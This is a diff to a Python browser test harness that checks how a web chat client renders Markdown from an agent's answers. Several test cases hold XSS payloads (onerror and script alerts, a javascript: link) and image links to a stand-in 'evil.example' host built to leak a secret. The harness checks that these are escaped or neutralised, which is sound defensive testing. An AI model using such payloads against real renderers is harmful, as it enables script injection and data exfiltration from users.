@@ -7,7 +7,8 @@ and Flightdeck in front of it on a free local port.
 `browser` drives headless Chromium through a journey (sign in, a session, a turn with a
 permission, a reload in the middle of a turn, a saved session reopened) and saves screenshots
 in the scratch directory, whose path is printed; it is removed only by hand. `FLIGHTDECK_CHROMIUM`
-names a Chromium other than Playwright's own.
+names a Chromium other than Playwright's own. `markdown` renders the `MARKDOWN` cases in Chromium
+and needs no Scramjet.
 """
 import argparse
 import json
@@ -26,8 +27,79 @@ import scripted_provider  # noqa: E402
 SCRIPT = [
     [{'text': 'I will run it.'}, {'call': 'bash', 'arguments': {'command': 'echo hello from the agent'}}],
     [{'text': 'The command printed hello. ' + 'This answer streams slowly, word by word. ' * 6, 'pace': 0.15}],
-    [{'text': 'Second answer.'}],
+    [{'text': 'Second answer.\n\n- **bold** and `code`\n- [the docs](https://example.com/docs)\n\n'
+               '```html\n<b>not markup</b>\n```\n\n![leak](https://evil.example/pixel.png)', 'pace': 0.02}],
 ]
+
+
+# Markdown and the HTML it renders to; what must never become markup is in the last ones.
+MARKDOWN = [
+    ('Plain *em* **strong** ***both*** ~~gone~~ `code`',
+     '<p>Plain <em>em</em> <strong>strong</strong> <strong><em>both</em></strong> <del>gone</del> <code>code</code></p>'),
+    ('2 * 3 * 4 and snake_case_name and a_b', '<p>2 * 3 * 4 and snake_case_name and a_b</p>'),
+    ('one\ntwo\n\nthree', '<p>one\ntwo</p><p>three</p>'),
+    ('# Title #\n### Small', '<h1>Title</h1><h3>Small</h3>'),
+    ('```rust\nfn main() {}\n  <b>x</b>\n```\nafter',
+     '<pre><code data-language="rust">fn main() {}\n  &lt;b&gt;x&lt;/b&gt;</code></pre><p>after</p>'),
+    ('```\nstill streaming', '<pre><code>still streaming</code></pre>'),
+    ('- a\n- b\n  - c\n- d', '<ul class="tight"><li><p>a</p></li><li><p>b</p><ul class="tight"><li><p>c</p></li></ul></li>'
+     '<li><p>d</p></li></ul>'),
+    ('1. one\n  - under\n2. two', '<ol class="tight"><li><p>one</p><ul class="tight"><li><p>under</p></li></ul></li>'
+     '<li><p>two</p></li></ol>'),
+    ('3. three\n\n4. four', '<ol start="3"><li><p>three</p></li><li><p>four</p></li></ol>'),
+    ('- [ ] todo\n- [x] done', '<ul class="tight"><li class="task"><span class="check">\u2610 </span><p>todo</p></li>'
+     '<li class="task"><span class="check">\u2611 </span><p>done</p></li></ul>'),
+    ('> quoted\n> **more**', '<blockquote><p>quoted\n<strong>more</strong></p></blockquote>'),
+    ('a\n\n---\n\nb', '<p>a</p><hr><p>b</p>'),
+    ('| A | B |\n|:--|--:|\n| `x\\|y` | 2 |\n| short |', '<div class="table"><table><thead><tr><th style="text-align: left;">A</th>'
+     '<th style="text-align: right;">B</th></tr></thead><tbody><tr><td style="text-align: left;"><code>x|y</code></td>'
+     '<td style="text-align: right;">2</td></tr><tr><td style="text-align: left;">short</td><td style="text-align: right;">'
+     '</td></tr></tbody></table></div>'),
+    ('[docs](https://example.com/a_b) and https://example.com/x. and <mailto:me@example.com>',
+     '<p><a href="https://example.com/a_b" rel="noopener noreferrer nofollow" target="_blank" title="https://example.com/a_b">'
+     'docs</a><span class="target"> (https://example.com/a_b)</span> and <a href="https://example.com/x" '
+     'rel="noopener noreferrer nofollow" target="_blank" title="https://example.com/x">https://example.com/x</a>. and '
+     '<a href="mailto:me@example.com" rel="noopener noreferrer nofollow" target="_blank" title="mailto:me@example.com">'
+     'mailto:me@example.com</a></p>'),
+    ('[**bold** https://inner.example](https://example.com)',
+     '<p><a href="https://example.com" rel="noopener noreferrer nofollow" target="_blank" title="https://example.com">'
+     '<strong>bold</strong> https://inner.example</a><span class="target"> (https://example.com)</span></p>'),
+    ('\\*not em\\* and \\`not code\\`', '<p>*not em* and `not code`</p>'),
+    ('<img src=x onerror=alert(1)><script>alert(2)</script>',
+     '<p>&lt;img src=x onerror=alert(1)&gt;&lt;script&gt;alert(2)&lt;/script&gt;</p>'),
+    ('[run](javascript:alert(1)) [rel](src/main.rs)',
+     '<p>run<span class="target"> (javascript:alert(1))</span> rel<span class="target"> (src/main.rs)</span></p>'),
+    ('![chart](https://evil.example/leak?d=secret)',
+     '<p><a href="https://evil.example/leak?d=secret" rel="noopener noreferrer nofollow" target="_blank" '
+     'title="https://evil.example/leak?d=secret">image: chart</a><span class="target"> '
+     '(https://evil.example/leak?d=secret)</span></p>'),
+]
+
+
+def markdown_cases(page):
+    """Each MARKDOWN case rendered in `page`, which has `markdown.js`; the failures."""
+    got = page.evaluate("""(cases) => cases.map(([text]) => {
+        const box = document.createElement('div');
+        box.append(markdown.render(text));
+        return box.innerHTML;
+    })""", MARKDOWN)
+    return ['%r\n  want %s\n  got  %s' % (text, want, have) for (text, want), have in zip(MARKDOWN, got) if want != have]
+
+
+def markdown_only():
+    from playwright.sync_api import sync_playwright
+    with sync_playwright() as playwright:
+        chromium = playwright.chromium.launch(executable_path=os.environ.get('FLIGHTDECK_CHROMIUM'))
+        page = chromium.new_page()
+        page.set_content('<!doctype html><body></body>')
+        page.add_script_tag(path=os.path.join(ROOT, 'web/markdown.js'))
+        page.add_script_tag(content='window.markdown = markdown;')
+        failed = markdown_cases(page)
+        chromium.close()
+    for failure in failed:
+        print('FAIL', failure)
+    print('FAIL' if failed else 'PASS', '%d of %d' % (len(MARKDOWN) - len(failed), len(MARKDOWN)))
+    return not failed
 
 
 def free_port():
@@ -150,6 +222,16 @@ def browser(url, token, work, far):
         other.keyboard.press('Control+Enter')
         expect(page.locator('.item.agent').last).to_contain_text('Second answer.')
         expect(other.locator('.item.agent').last).to_contain_text('Second answer.')
+        # Rendered as Markdown, links showing their target, nothing loaded or run.
+        answer = other.locator('.item.agent').last
+        expect(answer.locator('li strong')).to_have_text('bold')
+        expect(answer.locator('a').first).to_have_attribute('href', 'https://example.com/docs')
+        expect(answer.locator('.target').first).to_have_text(' (https://example.com/docs)')
+        expect(answer.locator('pre code')).to_have_text('<b>not markup</b>')
+        assert answer.locator('b, img').count() == 0
+        expect(page.locator('.item.agent').last.locator('pre code')).to_have_text('<b>not markup</b>')
+        failed = markdown_cases(other)
+        assert not failed, '\n'.join(failed)
         shot(other, 'desktop')
         # Closed, then reopened from the saved list: the replay shows the conversation.
         other.click('#open li.session button')
@@ -196,8 +278,10 @@ def browser(url, token, work, far):
 def main():
     parser = argparse.ArgumentParser()
     parser.add_argument('--scramjet', default='scramjet')
-    parser.add_argument('mode', choices=['serve', 'browser'])
+    parser.add_argument('mode', choices=['serve', 'browser', 'markdown'])
     arguments = parser.parse_args()
+    if arguments.mode == 'markdown':
+        sys.exit(0 if markdown_only() else 1)
     work = tempfile.mkdtemp(prefix='flightdeck-try-')
     far, far_url, far_token, restart = peer(arguments.scramjet, work)
     process, url, token, project = setup(arguments.scramjet, os.path.join(work, 'home'),
